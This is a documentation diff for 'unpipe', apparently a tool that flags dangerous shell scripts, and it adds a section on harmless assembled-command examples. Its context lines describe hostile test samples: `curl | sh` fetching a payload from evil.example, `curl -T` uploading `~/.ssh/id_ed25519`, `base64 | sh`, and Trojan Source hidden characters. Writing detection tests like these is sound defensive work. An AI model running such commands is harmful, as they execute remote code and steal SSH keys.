@@ -25,6 +25,25 @@ slightly on the host (for example `02` follows whichever package manager is dete
 | `07_hostile_all_blockers.sh`: nested `curl \| sh`, `eval` of a download, `curl -T ~/.ssh/...`, `base64 \| sh`, `bash <(curl ...)` | `python3 -m unpipe --plan examples/scripts/07_hostile_all_blockers.sh` | `risk: CRITICAL   executable: NO`; blockers `pipes unknown payload from https://evil.example/stage2.sh into sh`, `runs another script: eval ⟦...⟧`, `unrecognized command: curl -T $HOME/.ssh/id_ed25519 ... (curl sends data to a remote host)`, `pipes decoded payload into sh`, `... bash ⟦<(curl ...⟧`; inventory `1 UPLOAD(S)` and `[ssh] $HOME/.ssh/id_ed25519  (uploaded: ...)` |
 | `08_trojan_source.sh`, `09_zero_width.sh`, `10_ansi_escape.sh`: hidden characters (generated, see below) | `python3 examples/scripts/make_hostile.py "$TMPDIR/hostile"` then `python3 -m unpipe --plan "$TMPDIR/hostile/08_trojan_source.sh"` | `risk: CRITICAL   executable: NO`; a `!!! CRITICAL: the script text contains invisible, bidirectional or control characters` banner and one finding per character, e.g. `5:22 U+202E RIGHT-TO-LEFT OVERRIDE (...; in comment)` with the line shown escaped as `<U+202E RLO>`; 09 also reports the `cu<U+200B ZWSP>rl` command as unrecognized |
 
+## Safe examples of assembled commands
+
+Start with the four-stage pipeline to see one source line followed by four decoded commands.
+
+```sh
+python3 -m unpipe --plan examples/scripts/11_assembled_pipeline.sh
+python3 -m unpipe --plan examples/scripts/12_escaped_command.sh
+python3 -m unpipe --plan examples/scripts/13_assembled_unknown.sh
+```
+
+All three produce **CRITICAL** blockers because they construct command names. They only
+process text or read the clock. None downloads data, changes files or pipes text to a shell.
+
+| Example | What to look for |
+| --- | --- |
+| 11 · Four stages | One assignment expands to `sort`, `uniq`, `head -n 1` and `tr a-z A-Z`. The result is `APPLE`. |
+| 12 · Mixed escapes | Octal, hex and Unicode escapes resolve to `echo hello from unpipe`. |
+| 13 · Unknown argument | The command resolves to `echo Year: ⟦year⟧`. The year stays conditional because unpipe never runs `date`. |
+
 ## The hostile (hidden-character) samples
 
 Trojan Source characters must not sit in this repository as literal text, so they are produced by
